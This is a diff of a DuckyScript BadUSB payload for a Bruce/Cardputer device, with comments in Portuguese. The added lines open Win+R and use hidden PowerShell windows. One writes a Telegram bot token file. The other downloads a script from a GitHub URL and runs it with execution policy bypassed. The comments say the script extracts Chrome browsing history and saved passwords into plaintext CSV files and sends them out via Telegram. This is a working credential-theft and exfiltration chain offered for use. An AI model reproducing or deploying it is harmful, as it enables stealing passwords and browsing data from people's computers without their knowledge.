@@ -1,5 +1,5 @@
 REM ============================================================
-REM  Exportar-Chrome local (execucao direta, sem download, sem admin)
+REM  Exportar-Chrome via GitHub (sincrono, -File, sem admin)
 REM  Bruce / Cardputer ADV - BadUSB
 REM
 REM  Layout: o layout do Bruce precisa ser igual ao layout ativo
@@ -7,31 +7,43 @@ REM  do Windows no momento da digitacao:
 REM    - Bruce "Portuguese (Brazil)" + Windows pt-BR (ABNT2)
 REM    - ou Bruce "English (US)" + Windows English (US)
 REM
-REM  O .ps1 precisa ja existir na maquina no caminho abaixo (copia
-REM  local). Este DuckyScript NAO baixa nada da internet, nao usa
-REM  janela oculta e nao cria tg.txt (sem Telegram).
-REM    C:\Users\fiscal-01\Desktop\coockie\exportar-chrome.ps1
+REM  Telegram (opcional): o primeiro comando grava token e chat_id
+REM  em C:\Users\Public\tg.txt (se o arquivo ainda nao existir).
+REM  Substitua SEU_TOKEN_AQUI e SEU_CHAT_ID_AQUI apenas na copia do
+REM  cartao SD; nao commite o token no repositorio publico.
+REM  O .ps1 le e apaga o tg.txt no inicio (antes das etapas que
+REM  podem demorar/falhar) e envia historico.csv, senhas.csv e
+REM  resumo.txt via Telegram (sendDocument) no final. Sem config
+REM  valida, nao envia nada. senhas.csv vai em texto puro: use um
+REM  chat privado e apague as mensagens depois.
 REM
-REM  Sem UAC/admin (o .ps1 nao precisa de administrador). A janela
-REM  do PowerShell fica visivel e fecha sozinha ao terminar; o .ps1
-REM  nao faz nenhuma pergunta.
+REM  Fluxo: baixa o .ps1 de forma sincrona (iwr) para
+REM  C:\Users\Public\a.ps1; o if($?) so executa com -File se o
+REM  download terminar com sucesso. Nao ha retry automatico.
 REM
-REM  Fluxo: abre Executar (Win+R), digita o comando que executa o
-REM  .ps1 local com -PularExportChrome -EnviarParaCardputer.
-REM  O .ps1 gera historico.csv, senhas.csv e resumo.txt em
-REM  C:\Users\fiscal-01\Desktop\coockie\export-chrome-<data-hora>\
-REM  e aguarda ate 60 s o SD do Cardputer aparecer como Mass Storage
-REM  (no Cardputer: Files > Mass Storage). Ao aparecer, copia os tres
-REM  arquivos para a raiz do SD (export-chrome-<data-hora>\).
+REM  UAC: nao usado (este .ps1 nao precisa de administrador).
+REM  A janela roda oculta e fecha sozinha ao terminar.
 REM
-REM  As senhas v20 (App-Bound Encryption) nao sao obtidas aqui: isso
-REM  continua exigindo exportacao pelo proprio Chrome + confirmacao
-REM  do Windows e rodar o .ps1 com -SenhasCsv depois.
+REM  Saida: C:\Users\Public\export-chrome-<data-hora>\
+REM    historico.csv, senhas.csv, resumo.txt
 REM
-REM  Comando: 129 caracteres (limite do Win+R: ~259)
+REM  O .ps1 precisa do PowerShell 7 (pwsh) instalado; se for
+REM  iniciado pelo Windows PowerShell 5.1, ele se relanca no pwsh.
+REM  Com -PularExportChrome (usado abaixo) ele exporta o historico
+REM  e as senhas v10 e termina em ~1 s, sem fazer perguntas.
+REM  As senhas v20 (App-Bound Encryption) exigem exportacao pelo
+REM  proprio Chrome (Exportar senhas + confirmacao do Windows) e
+REM  nao sao obtidas por este DuckyScript.
+REM
+REM  Comando principal: 237 caracteres (limite do Win+R: ~259)
 REM ============================================================
 DELAY 1000
 GUI r
 DELAY 600
-STRING powershell -NoP -ep Bypass -File "C:\Users\fiscal-01\Desktop\coockie\exportar-chrome.ps1" -PularExportChrome -EnviarParaCardputer
+STRING powershell -NoP -w hidden -c "if(-not(Test-Path C:\Users\Public\tg.txt)){Set-Content C:\Users\Public\tg.txt 'SEU_TOKEN_AQUI SEU_CHAT_ID_AQUI'}"
+ENTER
+DELAY 2000
+GUI r
+DELAY 600
+STRING powershell -NoP -w hidden -c "iwr -useb https://github.com/gui-bsx/bad-usb/raw/main/Chrome/exportar-chrome.ps1 -OutFile C:\Users\Public\a.ps1; if($?){saps powershell '-w h -NoP -ep Bypass -File C:\Users\Public\a.ps1 -PularExportChrome'}"
 ENTER
